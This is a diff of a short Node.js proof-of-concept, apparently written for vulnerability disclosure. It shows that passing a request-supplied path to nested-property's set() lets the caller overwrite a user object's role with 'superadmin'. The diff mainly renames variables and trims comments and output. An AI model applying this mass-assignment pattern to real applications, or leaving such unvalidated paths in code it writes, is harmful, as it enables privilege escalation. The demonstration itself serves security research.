@@ -1,31 +1,31 @@
+/**
+ * Shows mass assignment when user-controlled paths go straight into nested-property.set().
+ */
+
+"use strict";
+
 const np = require("nested-property");
 
-console.log("=== Mass Assignment / Privilege Escalation PoC ===\n");
+console.log("=== Mass Assignment PoC ===\n");
 
-// 1. Simulate a backend user object loaded from a database
 const dbUser = {
   id: 42,
   username: "alice",
   role: "user",
-  settings: { theme: "light" }
+  settings: { theme: "light" },
 };
 
-// 2. Simulate an attacker sending a malicious JSON payload to an update endpoint
-const attackerPayload = {
+const requestUpdate = {
   path: "role",
-  value: "superadmin"
+  value: "superadmin",
 };
 
-console.log("Before Update:");
-console.log(dbUser);
+console.log("Before update:", dbUser);
 
-// 3. The application blindly uses nested-property to apply the update
-np.set(dbUser, attackerPayload.path, attackerPayload.value);
+np.set(dbUser, requestUpdate.path, requestUpdate.value);
 
-console.log("\nAfter Update:");
-console.log(dbUser);
+console.log("After update:", dbUser);
 
 if (dbUser.role === "superadmin") {
-  console.log("\n[!] VULNERABILITY CONFIRMED: Privilege Escalation successful via Mass Assignment.");
-  console.log("    The attacker overwrote a critical property by controlling the path.");
+  console.log("\nConfirmed: unvalidated path overwrote dbUser.role.");
 }
